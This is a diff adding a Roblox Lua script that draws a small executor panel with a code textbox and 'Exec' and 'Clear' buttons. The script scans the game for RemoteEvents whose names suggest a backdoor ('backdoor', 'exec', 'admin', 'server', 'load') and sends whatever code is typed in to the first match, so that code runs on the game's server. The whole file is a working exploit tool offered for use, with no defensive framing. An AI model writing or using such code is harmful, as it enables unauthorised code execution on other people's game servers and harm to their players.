@@ -1,0 +1,129 @@
+--[=[
+ d888b  db    db d888888b      .d888b.      db      db    db  .d8b.  
+88' Y8b 88    88   `88'        VP  `8D      88      88    88 d8' `8b 
+88      88    88    88            odD'      88      88    88 88ooo88 
+88  ooo 88    88    88          .88'        88      88    88 88~~~88 
+88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    @uniquadev
+ Y888P  ~Y8888P' Y888888P      888888D      Y88888P ~Y8888P' YP   YP  CONVERTER 
+
+designed using localmaze gui creator
+]=]
+
+local LMG2L = {};
+
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+
+LMG2L["Frame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
+LMG2L["Frame_2"]["Active"] = true;
+LMG2L["Frame_2"]["BorderSizePixel"] = 3;
+LMG2L["Frame_2"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["Frame_2"]["ClipsDescendants"] = true;
+LMG2L["Frame_2"]["Size"] = UDim2.new(0, 260, 0, 200);
+LMG2L["Frame_2"]["Position"] = UDim2.new(0, 38, 0, 52);
+LMG2L["Frame_2"]["BorderColor3"] = Color3.fromRGB(4, 82, 255);
+
+
+LMG2L["exec_3"] = Instance.new("TextButton", LMG2L["Frame_2"]);
+LMG2L["exec_3"]["TextWrapped"] = true;
+LMG2L["exec_3"]["BorderSizePixel"] = 5;
+LMG2L["exec_3"]["TextScaled"] = true;
+LMG2L["exec_3"]["TextColor3"] = Color3.fromRGB(49, 0, 255);
+LMG2L["exec_3"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["exec_3"]["Size"] = UDim2.new(0, 116, 0, 60);
+LMG2L["exec_3"]["BorderColor3"] = Color3.fromRGB(0, 16, 255);
+LMG2L["exec_3"]["Text"] = [[Exec]];
+LMG2L["exec_3"]["Name"] = [[exec]];
+LMG2L["exec_3"]["Position"] = UDim2.new(0, 8, 0, 132);
+
+
+LMG2L["LocalScript_4"] = Instance.new("LocalScript", LMG2L["exec_3"]);
+
+
+
+LMG2L["clear_5"] = Instance.new("TextButton", LMG2L["Frame_2"]);
+LMG2L["clear_5"]["TextWrapped"] = true;
+LMG2L["clear_5"]["BorderSizePixel"] = 5;
+LMG2L["clear_5"]["TextScaled"] = true;
+LMG2L["clear_5"]["TextColor3"] = Color3.fromRGB(0, 3, 255);
+LMG2L["clear_5"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["clear_5"]["Size"] = UDim2.new(0, 100, 0, 60);
+LMG2L["clear_5"]["BorderColor3"] = Color3.fromRGB(81, 0, 255);
+LMG2L["clear_5"]["Text"] = [[Clear]];
+LMG2L["clear_5"]["Name"] = [[clear]];
+LMG2L["clear_5"]["Position"] = UDim2.new(0, 152, 0, 134);
+
+
+LMG2L["LocalScript_6"] = Instance.new("LocalScript", LMG2L["clear_5"]);
+
+
+
+LMG2L["TextBox_7"] = Instance.new("TextBox", LMG2L["Frame_2"]);
+LMG2L["TextBox_7"]["BorderSizePixel"] = 5;
+LMG2L["TextBox_7"]["TextWrapped"] = true;
+LMG2L["TextBox_7"]["TextSize"] = 15;
+LMG2L["TextBox_7"]["TextColor3"] = Color3.fromRGB(41, 0, 255);
+LMG2L["TextBox_7"]["BackgroundColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["TextBox_7"]["Size"] = UDim2.new(0, 244, 0, 86);
+LMG2L["TextBox_7"]["Position"] = UDim2.new(0, 8, 0, 8);
+LMG2L["TextBox_7"]["BorderColor3"] = Color3.fromRGB(0, 23, 255);
+LMG2L["TextBox_7"]["Text"] = [[Put Require...]];
+
+
+local function C_4()
+	local script = LMG2L["LocalScript_4"];
+	local button = script.Parent	
+	local frame = button.Parent	
+	local textbox = frame:FindFirstChildWhichIsA("TextBox")	
+	
+	local function getRemote()	
+		for _, v in pairs(game:GetDescendants()) do	
+			if v:IsA("RemoteEvent") then	
+				local n = v.Name:lower()	
+				if n:find("exec") 	
+				   or n:find("server") 	
+				   or n:find("backdoor") 	
+				   or n:find("load") 	
+				   or n:find("remote") 	
+				   or n:find("admin") 	
+				   or v.Name == "RemoteEvent" 	
+				   or v.Name == "Remote Event" then	
+					return v	
+				end	
+			end	
+		end	
+		return nil	
+	end	
+	
+	local function execute()	
+		local code = textbox and textbox.Text or ""	
+		if code == "" then return end	
+	
+		local remote = getRemote()	
+		if not remote then	
+			warn("No RemoteEvent found.")	
+			return	
+		end	
+	
+		pcall(function()	
+			remote:FireServer(code)	
+		end)	
+	end	
+	
+	button.MouseButton1Click:Connect(execute)	
+end;
+task.spawn(C_4);
+local function C_6()
+	local script = LMG2L["LocalScript_6"];
+	local button = script.Parent	
+	local frame = button.Parent	
+	local textbox = frame:WaitForChild("TextBox")	
+	
+	button.MouseButton1Click:Connect(function()	
+		textbox.Text = ""	
+	end)	
+end;
+task.spawn(C_6);
+
+return LMG2L["ScreenGui_1"], require;
